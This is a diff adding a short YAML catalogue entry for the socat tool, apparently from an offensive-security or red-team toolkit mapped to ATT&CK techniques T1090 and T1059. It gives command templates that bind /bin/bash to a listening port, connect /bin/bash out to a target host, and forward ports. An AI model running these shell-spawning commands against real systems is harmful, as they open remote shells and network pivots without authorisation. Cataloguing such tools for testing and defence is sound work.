@@ -1,0 +1,14 @@
+name: socat
+purpose: Bidirectional data relay — netcat on steroids
+binary: socat
+invocations:
+  - description: Reverse shell listener
+    template: "socat TCP-LISTEN:{port},reuseaddr,fork EXEC:/bin/bash"
+    example: "socat TCP-LISTEN:4444,reuseaddr,fork EXEC:/bin/bash"
+  - description: Connect to listener
+    template: "socat TCP:{target}:{port} EXEC:/bin/bash"
+  - description: Port forward
+    template: "socat TCP-LISTEN:{lport},fork TCP:{target}:{rport}"
+attack_technique_ids:
+  - T1090
+  - T1059
